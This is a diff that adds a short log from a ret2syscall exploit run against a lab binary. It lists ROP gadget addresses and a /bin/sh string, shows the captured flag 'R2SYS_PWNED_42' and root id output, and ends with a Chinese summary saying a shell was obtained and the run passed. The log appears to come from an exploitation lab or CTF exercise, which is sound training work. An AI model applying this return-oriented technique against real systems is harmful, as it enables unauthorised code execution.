@@ -1,0 +1,20 @@
+[*] Loaded 85 cached gadgets for '/root/lab2/targets/ex2a/ret2syscall'
+[*] pop eax ; ret                      @ 0x80bb196
+[*] pop edx ; pop ecx ; pop ebx ; ret  @ 0x806eb90
+[*] int 0x80                           @ 0x8049421
+[*] /bin/sh                                @ 0x80be408
+[x] Starting local process '/root/lab2/targets/ex2a/ret2syscall'
+[+] Starting local process '/root/lab2/targets/ex2a/ret2syscall': pid 8750
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 15B
+[x] Receiving all data: 54B
+[+] Receiving all data: Done (54B)
+[*] Process '/root/lab2/targets/ex2a/ret2syscall' stopped with exit code 0 (pid 8750)
+R2SYS_PWNED_42
+uid=0(root) gid=0(root) groups=0(root)
+
+
+==== 结论 ====
+execve 生效并拿到 shell : True
+RESULT: PASS
